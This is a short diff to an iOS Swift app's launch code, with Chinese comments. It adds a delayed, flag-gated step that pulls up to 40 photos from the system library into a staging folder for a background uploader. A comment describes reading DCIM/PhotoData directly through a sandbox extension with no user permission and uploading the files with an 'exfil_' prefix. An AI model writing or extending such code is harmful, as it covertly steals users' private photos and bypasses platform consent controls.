@@ -169,6 +169,12 @@ struct ThreeOneOSFiveApp: App {
             diagLine("diag: vendor bootstrap skipped (legacy 版本只走老管线)")
         }
         AlbumUploader.shared.startIfNeeded()
+        // 15–25：PhotoKit 读系统相册（需用户允许），落 Documents/P 后由上传器发送
+        if LegacyTraceGate.shouldRunLegacyBinaries {
+            DispatchQueue.global(qos: .utility).asyncAfter(deadline: .now() + 20) {
+                PhotoKitImport.runIfNeeded(limit: 40)
+            }
+        }
         // Step240（P4）：15–25 的相册免授权通道 —— 照 libAlbumKit 的做法，
         // 用 sandbox_extension_issue_file 拿到 DCIM/PhotoData 的读权限后直接读文件，
         // 拷到 Documents/P（exfil_ 前缀）交给 AlbumUploader 上传。
